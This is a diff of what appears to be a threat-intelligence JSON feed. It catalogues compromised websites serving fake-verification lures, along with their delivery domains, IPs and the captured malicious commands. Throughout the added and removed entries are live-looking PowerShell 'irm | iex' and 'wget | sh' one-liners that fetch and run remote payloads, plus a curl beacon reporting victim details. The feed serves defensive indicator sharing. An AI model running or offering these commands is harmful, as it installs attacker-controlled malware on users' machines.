@@ -1,5 +1,108 @@
 [
   {
+    "UrlDomain": "avcilartasimacilik.cyou",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxe2pq16044a0omlpld1e313",
+    "ScannedAt": "2026-12-08T02:21:52.851000+00:00"
+  },
+  {
+    "UrlDomain": "samsunevdennakliyateve.com.tr",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "172.67.136.91"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxe2lcil041c0omlwkuetxue",
+    "ScannedAt": "2026-12-08T02:18:28.683000+00:00"
+  },
+  {
+    "UrlDomain": "moveaward.com",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "141.138.169.219"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=4d1a45a0-b629-4f02-a1da-661363b5cc68&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fmoveaward[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-08T02%3A17%3A40.182Z&lastShellAt=2026-12-08T02%3A17%3A40.182Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmxe2kljd040b0omllqupr6vt",
+    "ScannedAt": "2026-12-08T02:17:53.720000+00:00"
+  },
+  {
+    "UrlDomain": "kecioren-haber.cyou",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "IP": [
+      "104.21.7.16"
+    ],
+    "Related": [
+      {
+        "Value": "ocaoaooaevcian.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ocaoaooaevcian.com/h"
+    ],
+    "ReportId": "cmxe22qa003z80omlie2y8oxg",
+    "ScannedAt": "2026-12-08T02:04:00.090000+00:00"
+  },
+  {
     "UrlDomain": "akhisarevdenevenakliyat.cyou",
     "DeliveryUrl": [
       "worktogetherr.com"
@@ -8206,123 +8309,5 @@
     ],
     "ReportId": "cmx2nn5ab0qi10omlpy04i95a",
     "ScannedAt": "2026-11-30T02:34:30.455000+00:00"
-  },
-  {
-    "UrlDomain": "www.studiolegaleassociatoimprota.com",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "89.46.104.49"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/dd8880d2401f428f",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933431",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=6c720afc26340f39e9f29e7b7f48d8581b0b5f3c1f4d4716&amp;_v=29933431",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/dd8880d2401f428f'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/dd8880d2401f428f"
-    ],
-    "ReportId": "cmx2nkkjy0qcq0omlmn5k8etv",
-    "ScannedAt": "2026-11-30T02:32:30.298000+00:00"
-  },
-  {
-    "UrlDomain": "stonebrand.net",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/XmxppcOl8Uek27iV=b85d9a1a970a4d94"
-    ],
-    "IP": [
-      "5.144.131.244"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/XmxppcOl8Uek27iV=b85d9a1a970a4d94' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/XmxppcOl8Uek27iV=b85d9a1a970a4d94"
-    ],
-    "ReportId": "cmx2nbqms0q280omlzvxxmp4b",
-    "ScannedAt": "2026-11-30T02:25:38.267000+00:00"
-  },
-  {
-    "UrlDomain": "www.propresseservice.com",
-    "DeliveryUrl": [
-      "fauilinga.icu"
-    ],
-    "PayloadUrl": [
-      "https://fauilinga.icu/TW3cGiZqoTqkFESf=3d90dfb9639dc72d"
-    ],
-    "IP": [
-      "109.234.166.89"
-    ],
-    "Related": [],
-    "Payload": "irm 'https://fauilinga[.]icu/TW3cGiZqoTqkFESf=3d90dfb9639dc72d' | iex;",
-    "ResolvedDownloadUrl": [
-      "https://fauilinga.icu/TW3cGiZqoTqkFESf=3d90dfb9639dc72d"
-    ],
-    "ReportId": "cmx2mnihl0p4z0omlgl218wae",
-    "ScannedAt": "2026-11-30T02:06:47.961000+00:00"
-  },
-  {
-    "UrlDomain": "advancedssj.online",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "63.250.43.128"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/2692d172ec75c73c",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29933405",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://codes-veri.beer/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&_v=29933405",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/2692d172ec75c73c'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/2692d172ec75c73c"
-    ],
-    "ReportId": "cmx2mma8a0p2h0omll83h9abf",
-    "ScannedAt": "2026-11-30T02:05:50.606000+00:00"
-  },
-  {
-    "UrlDomain": "interfilmnaron.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "213.133.99.243"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx2mls8p0p1f0omlj19kd60s",
-    "ScannedAt": "2026-11-30T02:05:27.292000+00:00"
   }
 ]
